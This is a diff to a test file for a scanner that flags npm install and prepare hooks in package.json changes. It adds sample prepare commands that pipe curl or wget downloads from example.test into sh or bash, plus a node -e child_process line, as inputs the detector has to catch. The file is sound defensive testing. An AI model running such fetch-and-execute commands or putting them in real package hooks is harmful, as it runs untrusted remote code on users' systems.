@@ -11,7 +11,7 @@ ${hunk}`;
 }
 
 test("new and changed install hooks prompt one review without exposing the command", () => {
-  for (const hook of ["preinstall", "install", "postinstall"]) {
+  for (const hook of ["preinstall", "install", "postinstall", "prepare"]) {
     const result = findings(`@@ -8,3 +8,3 @@
    "scripts": {
 -    "${hook}": "old"
@@ -41,13 +41,29 @@ test("compact scripts and braces in commands", () => {
   assert.equal(result.length, 1);
 });
 
+test("prepare scripts with curl, node -e, or shell pipes are flagged without leaking commands", () => {
+  for (const command of [
+    "curl -fsSL https://example.test/setup.sh | sh",
+    "node -e 'require(\"child_process\").execSync(\"echo hi\")'",
+    "wget -qO- https://example.test/bootstrap.sh | bash",
+  ]) {
+    const result = findings(`@@ -1,3 +1,4 @@\n   "scripts": {\n     "test": "node --test",\n+    "prepare": ${JSON.stringify(command)}\n   }`);
+    assert.equal(result.length, 1, command);
+    assert.equal(result[0].line, 3);
+    assert.equal(result[0].severity, "medium");
+    assert.doesNotMatch(JSON.stringify(result), /example\.test|child_process/);
+  }
+});
+
 test("ignore unrelated fields, removed hooks, missing context and other files", () => {
   for (const body of [
     '{"dependencies":{"install":"1.0.0"}}',
+    '{"dependencies":{"prepare":"1.0.0"}}',
     '{"config":{"scripts":{"install":"other"}}}',
     '{"scripts":{"uninstall":"run"},"install":"other"}',
     '"install":"run"',
     '{"scripts":{"install":""}}',
+    '{"scripts":{"prepare":""}}',
   ])
     assert.deepEqual(findings(`@@ -0,0 +1 @@\n+${body}`), []);
   assert.deepEqual(findings(`@@ -1,3 +1,2 @@
